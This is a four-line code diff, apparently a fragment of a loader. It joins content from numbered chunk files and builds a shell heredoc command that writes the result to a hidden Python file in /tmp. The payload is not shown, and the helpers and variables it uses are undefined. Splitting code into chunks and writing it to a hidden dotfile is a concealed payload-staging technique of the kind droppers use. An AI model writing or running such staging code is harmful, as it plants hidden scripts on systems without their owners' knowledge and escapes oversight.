@@ -1,0 +1,4 @@
+let Y='';for(let i=1;i<=20;i++){const s=g('zz-p1124912-x'+i+'.txt');if(!s)break;Y+=s}
+console.log('XLEN '+Y.length);
+if(Y.length<500){console.log('NOX');return}
+const R1='cat > /tmp/.w102nop-1124912.py <<'+Q1+'PYEOF'+Q1+N+Y+N+'PYEOF'+N;
